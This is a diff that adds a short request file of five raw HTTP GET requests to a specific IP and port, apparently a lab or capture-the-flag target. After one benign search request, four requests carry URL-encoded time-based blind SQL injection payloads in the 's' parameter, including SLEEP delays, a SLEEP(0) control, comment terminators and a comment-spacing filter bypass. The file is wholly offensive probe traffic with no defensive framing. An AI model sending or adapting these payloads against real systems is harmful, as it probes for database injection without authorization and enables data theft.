@@ -1,0 +1,35 @@
+### 1 /?s=hello
+GET /?s=hello HTTP/1.1
+Host: 110.42.47.164:32018
+User-Agent: Mozilla/5.0
+Accept: */*
+Connection: close
+
+### 2 /?s=hello%27%20AND%20SLEEP%283%29%20AND%20%271%27%3D%271
+GET /?s=hello%27%20AND%20SLEEP%283%29%20AND%20%271%27%3D%271 HTTP/1.1
+Host: 110.42.47.164:32018
+User-Agent: Mozilla/5.0
+Accept: */*
+Connection: close
+
+### 3 /?s=hello%27%20AND%20SLEEP%280%29%20AND%20%271%27%3D%271
+GET /?s=hello%27%20AND%20SLEEP%280%29%20AND%20%271%27%3D%271 HTTP/1.1
+Host: 110.42.47.164:32018
+User-Agent: Mozilla/5.0
+Accept: */*
+Connection: close
+
+### 4 /?s=hello%27%20AND%20SLEEP%285%29%23
+GET /?s=hello%27%20AND%20SLEEP%285%29%23 HTTP/1.1
+Host: 110.42.47.164:32018
+User-Agent: Mozilla/5.0
+Accept: */*
+Connection: close
+
+### 5 /?s=hello%27%2f%2a%2a%2fAND%2f%2a%2a%2fSLEEP%283%29%23
+GET /?s=hello%27%2f%2a%2a%2fAND%2f%2a%2a%2fSLEEP%283%29%23 HTTP/1.1
+Host: 110.42.47.164:32018
+User-Agent: Mozilla/5.0
+Accept: */*
+Connection: close
+
